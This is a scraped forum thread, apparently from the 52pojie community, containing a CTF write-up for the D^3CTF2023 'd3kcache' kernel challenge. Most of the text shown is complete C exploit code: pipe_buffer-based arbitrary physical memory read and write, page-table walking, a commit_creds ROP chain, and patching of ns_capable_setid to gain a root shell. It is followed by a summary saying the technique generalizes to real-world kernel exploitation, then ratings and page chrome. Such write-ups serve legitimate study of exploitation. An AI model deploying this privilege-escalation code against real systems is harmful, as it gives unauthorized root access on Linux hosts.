+&nbsp; &nbsp; return (buf[PMD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+}
+
+void vaddr_remapping(size_t pgd_addr, size_t vaddr, size_t paddr)
+{
+&nbsp; &nbsp; size_t buf[0x1000];
+&nbsp; &nbsp; size_t pud_addr, pmd_addr, pte_addr;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pgd_addr), buf);
+&nbsp; &nbsp; pud_addr = (buf[PGD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pud_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pud_addr), buf);
+&nbsp; &nbsp; pmd_addr = (buf[PUD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pmd_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pmd_addr), buf);
+&nbsp; &nbsp; pte_addr = (buf[PMD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pte_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pte_addr), buf);
+&nbsp; &nbsp; buf[PTE_ENTRY(vaddr)] = paddr | 0x8000000000000867; /* mark it writable */
+&nbsp; &nbsp; arbitrary_write_by_pipe((void*) direct_map_addr_to_page_addr(pte_addr), buf,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 0xff0);
+}
+
+void pgd_vaddr_resolve(void)
+{
+&nbsp; &nbsp; puts("<li> Reading current task_struct...");
+
+&nbsp; &nbsp; /* read current task_struct */
+&nbsp; &nbsp; current_task_page = direct_map_addr_to_page_addr(current_task);
+&nbsp; &nbsp; arbitrary_read_by_pipe((struct page*) current_task_page, buf);
+&nbsp; &nbsp; arbitrary_read_by_pipe((struct page*) (current_task_page+0x40), &buf[512]);
+
+&nbsp; &nbsp; tsk_buf = (size_t*) ((size_t) buf + (current_task & 0xfff));
+&nbsp; &nbsp; stack_addr = tsk_buf[4];
+&nbsp; &nbsp; mm_struct_addr = tsk_buf[292];
+
+&nbsp; &nbsp; printf("\033[34m\033[1m<li> kernel stack's addr:\033[0m0x%lx\n",stack_addr);
+&nbsp; &nbsp; printf("\033[34m\033[1m<li> mm_struct's addr:\033[0m0x%lx\n",mm_struct_addr);
+
+&nbsp; &nbsp; mm_struct_page = direct_map_addr_to_page_addr(mm_struct_addr);
+
+&nbsp; &nbsp; printf("\033[34m\033[1m<li> mm_struct's page:\033[0m0x%lx\n",mm_struct_page);
+
+&nbsp; &nbsp; /* read mm_struct */
+&nbsp; &nbsp; arbitrary_read_by_pipe((struct page*) mm_struct_page, buf);
+&nbsp; &nbsp; arbitrary_read_by_pipe((struct page*) (mm_struct_page+0x40), &buf[512]);
+
+&nbsp; &nbsp; mm_struct_buf = (size_t*) ((size_t) buf + (mm_struct_addr & 0xfff));
+
+&nbsp; &nbsp; /* only this is a virtual addr, others in page table are all physical addr*/
+&nbsp; &nbsp; pgd_addr = mm_struct_buf[9];
+
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Got kernel page table of current task:\033[0m"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"0x%lx\n\n", pgd_addr);
+}
+
+/**
+ * It may also be okay to write ROP chain on pipe_write's stack, if there's
+ * no CONFIG_RANDOMIZE_KSTACK_OFFSET_DEFAULT(it can also be bypass by RETs). 
+ * But what I want is a more novel and general exploitation that 
+ * doesn't need any information about the kernel image. 
+ * So just simply overwrite the task_struct is good :)
+ * 
+ * If you still want a normal ROP, refer to following codes.
+*/
+
+#define COMMIT_CREDS 0xffffffff811284e0
+#define SWAPGS_RESTORE_REGS_AND_RETURN_TO_USERMODE 0xffffffff82201a90
+#define INIT_CRED 0xffffffff83079ee8
+#define POP_RDI_RET 0xffffffff810157a9
+#define RET 0xffffffff810157aa
+
+void privilege_escalation_by_rop(void)
+{
+&nbsp; &nbsp; size_t rop[0x1000], idx = 0; 
+
+&nbsp; &nbsp; /* resolving some vaddr */
+&nbsp; &nbsp; pgd_vaddr_resolve();
+
+&nbsp; &nbsp; /* reading the page table directly to get physical addr of kernel stack*/
+&nbsp; &nbsp; puts("<li> Reading page table...");
+
+&nbsp; &nbsp; stack_addr_another = vaddr_resolve(pgd_addr, stack_addr);
+&nbsp; &nbsp; stack_addr_another &= (~PAGE_ATTR_NX); /* N/X bit */
+&nbsp; &nbsp; stack_addr_another += page_offset_base;
+
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Got another virt addr of kernel stack: \033[0m"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"0x%lx\n\n", stack_addr_another);
+
+&nbsp; &nbsp; /* construct the ROP */
+&nbsp; &nbsp; for (int i = 0; i &lt; ((0x1000 - 0x100) / 8); i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;rop[idx++] = RET + kernel_offset;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; rop[idx++] = POP_RDI_RET + kernel_offset;
+&nbsp; &nbsp; rop[idx++] = INIT_CRED + kernel_offset;
+&nbsp; &nbsp; rop[idx++] = COMMIT_CREDS + kernel_offset;
+&nbsp; &nbsp; rop[idx++] = SWAPGS_RESTORE_REGS_AND_RETURN_TO_USERMODE +54 + kernel_offset;
+&nbsp; &nbsp; rop[idx++] = *(size_t*) "arttnba3";
+&nbsp; &nbsp; rop[idx++] = *(size_t*) "arttnba3";
+&nbsp; &nbsp; rop[idx++] = (size_t) get_root_shell;
+&nbsp; &nbsp; rop[idx++] = user_cs;
+&nbsp; &nbsp; rop[idx++] = user_rflags;
+&nbsp; &nbsp; rop[idx++] = user_sp;
+&nbsp; &nbsp; rop[idx++] = user_ss;
+
+&nbsp; &nbsp; stack_page = direct_map_addr_to_page_addr(stack_addr_another);
+
+&nbsp; &nbsp; puts("<li> Hijacking current task's stack...");
+
+&nbsp; &nbsp; sleep(5);
+
+&nbsp; &nbsp; arbitrary_write_by_pipe((struct page*) (stack_page + 0x40 * 3), rop, 0xff0);
+}
+
+void privilege_escalation_by_usma(void)
+{
+&nbsp; &nbsp; #define NS_CAPABLE_SETID 0xffffffff810fd2a0
+
+&nbsp; &nbsp; char *kcode_map, *kcode_func;
+&nbsp; &nbsp; size_t dst_paddr, dst_vaddr, *rop, idx = 0;
+
+&nbsp; &nbsp; /* resolving some vaddr */
+&nbsp; &nbsp; pgd_vaddr_resolve();
+
+&nbsp; &nbsp; kcode_map = mmap((void*) 0x114514000, 0x2000, PROT_READ | PROT_WRITE, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;MAP_ANONYMOUS | MAP_PRIVATE, -1, 0);
+&nbsp; &nbsp; if (!kcode_map) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to create mmap area!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* because of lazy allocation, we need to write it manually */
+&nbsp; &nbsp; for (int i = 0; i &lt; 8; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;kcode_map[i] = "arttnba3"[i];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;kcode_map[i + 0x1000] = "arttnba3"[i];
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* overwrite kernel code seg to exec shellcode directly :) */
+&nbsp; &nbsp; dst_vaddr = NS_CAPABLE_SETID + kernel_offset;
+&nbsp; &nbsp; printf("\033[34m\033[1m<li> vaddr of ns_capable_setid is: \033[0m0x%lx\n",
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;dst_vaddr);
+
+&nbsp; &nbsp; dst_paddr = vaddr_resolve_for_3_level(pgd_addr, dst_vaddr);
+&nbsp; &nbsp; dst_paddr += 0x1000 * PTE_ENTRY(dst_vaddr);
+
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Got ns_capable_setid's phys addr: \033[0m"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"0x%lx\n\n", dst_paddr);
+
+&nbsp; &nbsp; /* remapping to our mmap area */
+&nbsp; &nbsp; vaddr_remapping(pgd_addr, 0x114514000, dst_paddr);
+&nbsp; &nbsp; vaddr_remapping(pgd_addr, 0x114514000 + 0x1000, dst_paddr + 0x1000);
+
+&nbsp; &nbsp; /* overwrite kernel code segment directly */
+
+&nbsp; &nbsp; puts("<li> Start overwriting kernel code segment...");
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* The setresuid() check for user's permission by ns_capable_setid(),
+&nbsp; &nbsp;&nbsp;&nbsp;* so we can just patch it to let it always return true :)
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; memset(kcode_map + (NS_CAPABLE_SETID & 0xfff), '\x90', 0x40); /* nop */
+&nbsp; &nbsp; memcpy(kcode_map + (NS_CAPABLE_SETID & 0xfff) + 0x40, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"\xf3\x0f\x1e\xfa"&nbsp;&nbsp;/* endbr64 */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"H\xc7\xc0\x01\x00\x00\x00"&nbsp;&nbsp;/* mov rax, 1 */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"\xc3", /* ret */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;12);
+
+&nbsp; &nbsp; /* get root now :) */
+&nbsp; &nbsp; puts("<li> trigger evil ns_capable_setid() in setresuid()...\n");
+
+&nbsp; &nbsp; sleep(5);
+
+&nbsp; &nbsp; setresuid(0, 0, 0);
+&nbsp; &nbsp; get_root_shell();
+}
+
+/**
+ * Just for testing CFI's availability :)
+*/
+void trigger_control_flow_integrity_detection(void)
+{
+&nbsp; &nbsp; size_t buf[0x1000];
+&nbsp; &nbsp; struct pipe_buffer *pbuf = (void*) ((size_t)buf + TRD_PIPE_BUF_SZ);
+&nbsp; &nbsp; struct pipe_buf_operations *ops, *ops_addr;
+
+&nbsp; &nbsp; ops_addr = (struct pipe_buf_operations*) 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;(((size_t) info_pipe_buf.page - vmemmap_base) / 0x40 * 0x1000);
+&nbsp; &nbsp; ops_addr = (struct pipe_buf_operations*)((size_t)ops_addr+page_offset_base);
+
+&nbsp; &nbsp; /* two random gadget :) */
+&nbsp; &nbsp; ops = (struct pipe_buf_operations*) buf;
+&nbsp; &nbsp; ops-&gt;confirm = (void*)(0xffffffff81a78568 + kernel_offset);
+&nbsp; &nbsp; ops-&gt;release = (void*)(0xffffffff816196e6 + kernel_offset);
+
+&nbsp; &nbsp; for (int i = 0; i &lt; 10; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pbuf-&gt;ops = ops_addr;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pbuf = (struct pipe_buffer *)((size_t) pbuf + TRD_PIPE_BUF_SZ);
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; evil_2nd_buf.page = info_pipe_buf.page;
+&nbsp; &nbsp; evil_2nd_buf.offset = 0;
+&nbsp; &nbsp; evil_2nd_buf.len = 0;
+
+&nbsp; &nbsp; /* hijack the 4th pipe pointing to 2nd pipe */
+&nbsp; &nbsp; write(pipe_fd[self_3rd_pipe_pid][1],&evil_4th_buf,sizeof(evil_4th_buf));
+
+&nbsp; &nbsp; /* hijack the 2nd pipe for arbitrary read, 3rd pipe point to 4th pipe */
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1],&evil_2nd_buf,sizeof(evil_2nd_buf));
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; temp_zero_buf, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; TRD_PIPE_BUF_SZ - sizeof(evil_2nd_buf));
+
+&nbsp; &nbsp; /* hijack the 3rd pipe to point to 4th pipe */
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1],&evil_3rd_buf,sizeof(evil_3rd_buf));
+
+&nbsp; &nbsp; /* write data into dst page */
+&nbsp; &nbsp; write(pipe_fd[self_2nd_pipe_pid][1], buf, 0xf00); 
+
+&nbsp; &nbsp; /* trigger CFI... */
+&nbsp; &nbsp; puts("[=] triggering CFI's detection...\n");
+&nbsp; &nbsp; sleep(5);
+&nbsp; &nbsp; close(pipe_fd[self_2nd_pipe_pid][0]);
+&nbsp; &nbsp; close(pipe_fd[self_2nd_pipe_pid][1]);
+}
+
+int main(int argc, char **argv, char **envp)
+{
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* Step.O - fundamental works
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+
+&nbsp; &nbsp; save_status();
+
+&nbsp; &nbsp; /* bind core to 0 */
+&nbsp; &nbsp; bind_core(0);
+
+&nbsp; &nbsp; /* dev file */
+&nbsp; &nbsp; dev_fd = open("/dev/d3kcache", O_RDWR);
+&nbsp; &nbsp; if (dev_fd &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to open /dev/d3kcache!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* spray pgv pages */
+&nbsp; &nbsp; prepare_pgv_system();
+&nbsp; &nbsp; prepare_pgv_pages();
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* Step.I - page-level heap fengshui to make a cross-cache off-by-null,
+&nbsp; &nbsp;&nbsp;&nbsp;* making two pipe_buffer pointing to the same pages
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; corrupting_first_level_pipe_for_page_uaf();
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* Step.II - re-allocate the victim page to pipe_buffer,
+&nbsp; &nbsp;&nbsp;&nbsp;* leak page-related address and construct a second-level pipe uaf
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; corrupting_second_level_pipe_for_pipe_uaf();
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* Step.III - re-allocate the second-level victim page to pipe_buffer,
+&nbsp; &nbsp;&nbsp;&nbsp;* construct three self-page-pointing pipe_buffer 
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; building_self_writing_pipe();
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* Step.IV - leaking fundamental information by pipe
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; info_leaking_by_arbitrary_pipe();
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* Step.V - different method of exploitation
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+
+&nbsp; &nbsp; if (argv[1] && !strcmp(argv[1], "rop")) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* traditionally root by rop */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;privilege_escalation_by_rop();
+&nbsp; &nbsp; } else if (argv[1] && !strcmp(argv[1], "cfi")) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* extra - check for CFI's availability */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;trigger_control_flow_integrity_detection();
+&nbsp; &nbsp; } else if (argv[1] && !strcmp(argv[1], "usma")) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;privilege_escalation_by_usma();
+&nbsp; &nbsp; }else {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* default: root by seeking init_task and overwrite current */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;privilege_escalation_by_task_overwrite();
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* we SHOULDN'T get there, so panic :( */
+&nbsp; &nbsp; trigger_control_flow_integrity_detection();
+
+&nbsp; &nbsp; return 0;
+}
+</code></pre>
+<h2 id="46678094_0x03.-总结">0x03. 总结</h2>
+<p>在这道 kernel pwn 题目当中我们成功在一个非常极端的环境下完成了内核漏洞利用，如果将官方解在不同漏洞场景下进行推广，得益于 <code>pipe_buffer</code> 大小的可调节性以及无需 <code>bzImage</code> 信息便能完成提权的便捷性，<strong>这个方法可以被很快地应用并推广到绝大部分的漏洞上，并在真实场景下完成漏洞利用</strong></p>
+<p>类似的改写 <code>pipe_buffer.page</code> 的方法早已被应用到<a rel="nofollow noopener" href="https://i.blackhat.com/USA-22/Wednesday/US-22-Jin-Monitoring-Surveillance-Vendors.pdf" target="_blank" rel="noopener noreferrer nofollow">实战的安卓攻防</a>当中，同时<a rel="nofollow noopener" href="https://interruptlabs.co.uk/labs/pipe_buffer/" target="_blank" rel="noopener noreferrer nofollow">来自 Interrupt Labs 的研究员也在去年发现了这种方法</a></p></div>
+<div class="parsedown-markdown-end_FLAG_ZXSQ" style="display:none"></div></td></tr></table>
+
+
+</div>
+<div id="comment_46678094" class="cm">
+</div>
+
+<h3 class="psth xs1"><span class="icon_ring vm"></span>免费评分</h3>
+<dl id="ratelog_46678094" class="rate">
+<dd style="margin:0">
+<div id="post_rate_46678094"></div>
+<table class="ratl">
+<tr>
+<th class="xw1" width="120"><a href="forum.php?mod=misc&amp;action=viewratings&amp;tid=1784403&amp;pid=46678094" onclick="showWindow('viewratings', this.href)" title="查看全部评分"> 参与人数 <span class="xi1">13</span></a></th><th class="xw1" width="80">吾爱币 <i><span class="xi1">+15</span></i></th>
+<th class="xw1" width="80">热心值 <i><span class="xi1">+12</span></i></th>
+<th>
+<a href="javascript:;" onclick="toggleRatelogCollapse('ratelog_46678094', this);" class="y xi2 op">收起</a>
+<i class="txt_h">理由</i>
+</th>
+</tr>
+<tbody class="ratl_l"><tr id="rate_46678094_1278926">
+<td>
+<a href="home.php?mod=space&amp;uid=1278926" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/27/89/26_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1278926" target="_blank">sam喵喵</a>
+</td><td class="xg1"></td>
+<td class="xi1"> + 1</td>
+<td class="xg1">谢谢@Thanks！</td>
+</tr>
+<tr id="rate_46678094_1958740">
+<td>
+<a href="home.php?mod=space&amp;uid=1958740" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/95/87/40_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1958740" target="_blank">1amfree</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">谢谢@Thanks！</td>
+</tr>
+<tr id="rate_46678094_1843707">
+<td>
+<a href="home.php?mod=space&amp;uid=1843707" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/84/37/07_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1843707" target="_blank">1MajorTom1</a>
+</td><td class="xg1"></td>
+<td class="xi1"> + 1</td>
+<td class="xg1">热心回复！</td>
+</tr>
+<tr id="rate_46678094_1534473">
+<td>
+<a href="home.php?mod=space&amp;uid=1534473" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/53/44/73_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1534473" target="_blank">zj_tj</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">热心回复！</td>
+</tr>
+<tr id="rate_46678094_1153582">
+<td>
+<a href="home.php?mod=space&amp;uid=1153582" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/15/35/82_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1153582" target="_blank">抱歉、</a>
+</td><td class="xi1"> + 1</td>
+<td class="xg1"></td>
+<td class="xg1">用心讨论，共获提升！</td>
+</tr>
+<tr id="rate_46678094_1925642">
+<td>
+<a href="home.php?mod=space&amp;uid=1925642" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/92/56/42_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1925642" target="_blank">allspark</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">用心讨论，共获提升！</td>
+</tr>
+<tr id="rate_46678094_2015780">
+<td>
+<a href="home.php?mod=space&amp;uid=2015780" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/002/01/57/80_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=2015780" target="_blank">N1san</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">感谢发布原创作品，吾爱破解论坛因你更精彩！</td>
+</tr>
+<tr id="rate_46678094_338221">
+<td>
+<a href="home.php?mod=space&amp;uid=338221" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/000/33/82/21_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=338221" target="_blank">klise</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">非常感谢，恕我直言，这些文字的AI味很重</td>
+</tr>
+<tr id="rate_46678094_888846">
+<td>
+<a href="home.php?mod=space&amp;uid=888846" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/000/88/88/46_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=888846" target="_blank">yixi</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">谢谢@Thanks！</td>
+</tr>
+<tr id="rate_46678094_824356">
+<td>
+<a href="home.php?mod=space&amp;uid=824356" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/000/82/43/56_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=824356" target="_blank">fengbolee</a>
+</td><td class="xi1"> + 2</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">欢迎分析讨论交流，吾爱破解论坛有你更精彩！</td>
+</tr>
+<tr id="rate_46678094_1312610">
+<td>
+<a href="home.php?mod=space&amp;uid=1312610" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/31/26/10_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1312610" target="_blank">jjjzw</a>
+</td><td class="xi1"> + 2</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">用心讨论，共获提升！</td>
+</tr>
+<tr id="rate_46678094_1925045">
+<td>
+<a href="home.php?mod=space&amp;uid=1925045" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/92/50/45_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1925045" target="_blank">peiwithhao</a>
+</td><td class="xi1"> + 3</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">师傅tql</td>
+</tr>
+<tr id="rate_46678094_1915800">
+<td>
+<a href="home.php?mod=space&amp;uid=1915800" target="_blank"><img src="https://avatar.52pojie.cn/data/avatar/001/91/58/00_avatar_small.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_small.gif'" /></a> <a href="home.php?mod=space&amp;uid=1915800" target="_blank">Bob5230</a>
+</td><td class="xi1"> + 1</td>
+<td class="xi1"> + 1</td>
+<td class="xg1">用心讨论，共获提升！</td>
+</tr>
+</tbody>
+</table>
+<p class="ratc">
+<a href="forum.php?mod=misc&amp;action=viewratings&amp;tid=1784403&amp;pid=46678094" onclick="showWindow('viewratings', this.href)" title="查看全部评分" class="xi2">查看全部评分</a>
+</p>
+</dd>
+</dl>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div id="p_btn" class="mtw mbm hm cl">
+<a href="home.php?mod=spacecp&amp;ac=favorite&amp;type=thread&amp;id=1784403&amp;formhash=016523f8" rel="nofollow" id="k_favorite" onclick="showWindow(this.id, this.href, 'get', 0);" onmouseover="this.title = $('favoritenumber').innerHTML + ' 人收藏'" title="收藏本帖"><i><img src="https://static.52pojie.cn/static/image/common/fav.gif" alt="收藏" />收藏<span id="favoritenumber">19</span></i></a>
+<a href="javascript:;" id="ak_rate" onclick="showWindow('rate', 'forum.php?mod=misc&action=rate&tid=1784403&pid=46678094', 'get', -1);return false;" title="评分表立场"><i><img src="https://static.52pojie.cn/static/image/common/agree.gif" alt="免费评分" />免费评分</i></a>
+<a href="forum.php?mod=collection&amp;action=edit&amp;op=addthread&amp;tid=1784403" rel="nofollow" id="k_collect" onclick="showWindow(this.id, this.href);return false;" onmouseover="this.title = $('collectionnumber').innerHTML + ' 人淘帖'" title="淘好帖进专辑"><i><img src="https://static.52pojie.cn/static/image/common/collection.png" alt="分享" />淘帖<span id="collectionnumber" style="display:none">0</span></i></a>
+<a id="recommend_add" href="forum.php?mod=misc&amp;action=recommend&amp;do=add&amp;tid=1784403&amp;hash=016523f8" rel="nofollow" onclick="ajaxmenu(this, 3000, 1, 0, '43', 'recommendupdate(1)');return false;" onmouseover="this.title = $('recommendv_add').innerHTML + ' 人有用'" title="顶一下"><i><img src="https://static.52pojie.cn/static/image/common/rec_add.gif" alt="有用" />有用<span id="recommendv_add">1</span></i></a>
+<a id="pjf_sh" class="pjf-mh" href="javascript:;" title="微信分享" data-u="https://www.52pojie.cn/thread-1784403-1-1.html" data-t="[D^3CTF2023]d3kcache: 从 null-byte cross-cache overflow 到任意物理内存读写" data-s="(出处: 吾爱破解 - 52pojie.cn)" data-mt="微信扫码分享帖子" data-g="打开微信「扫一扫」，点击右上角即可发送给好友或分享到朋友圈" data-cb="复制帖子链接" data-ok="已复制" data-ld="二维码生成中..." data-er="二维码加载失败，请点击下方复制链接" data-js="source/plugin/pojie52_float/static/qr.js?v=1.2.2"><i><em class="pjf-i pjf-i-wx"></em>微信分享</i></a></div>
+<div class="sign" style="max-height:200px;maxHeightIE:200px;"><a rel="nofollow noopener" href="https://arttnba3.cn" target="_blank"><font color="DeepSkyBlue"><strong>My blog</strong></font></a><br />
+<a rel="nofollow noopener" href="https://github.com/arttnba3" target="_blank"><font color="Green"><strong>My github</strong></font></a><br />
+<a rel="nofollow noopener" href="https://github.com/arttnba3/Linux-kernel-exploitation" target="_blank"><font color="Red">Everything about <strong>Linux kernel exploitation</strong></font></a>：）</div>
+<div class="vw50_kfc_pb"><span style="color:#008000;"><p>发帖前要善用<strong>【<a href="//www.52pojie.cn/search.php"target="_blank">论坛搜索</a>】</strong>功能，那里可能会有你要找的答案或者已经有人发布过相同内容了，请勿重复发帖。</p></span></div></td>
+</tr>
+<tr id="_postposition46678094"></tr>
+<tr>
+<td class="pls"></td>
+<td class="plc" style="overflow:visible;">
+<div class="po hin">
+<div class="pob cl">
+<em>
+</em>
+
+<p>
+<a href="javascript:;" onclick="showWindow('miscreport46678094', 'misc.php?mod=report&rtype=post&rid=46678094&tid=1784403&fid=59', 'get', -1);return false;">举报</a>
+</p>
+
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table>
+</div><div id="post_46685314" ><table id="pid46685314" class="plhin" summary="pid46685314" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar46685314" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=1925045" target="_blank" rel="nofollow" class="xw1">peiwithhao</a><a href="home.php?mod=spacecp&amp;ac=profile&amp;op=verify&amp;vid=2" target="_blank"><img src="https://attach.52pojie.cn/common/c8/common_2_verify_icon.gif" class="vm" alt="论坛大牛" title="论坛大牛" /></a>
+
+</div>
+</div>
+<div class="p_pop blk bui card_gender_0" id="userinfo46685314" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo46685314_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=1925045" target="_blank" class="xi2">peiwithhao</a></strong>
+<em>当前离线</em>
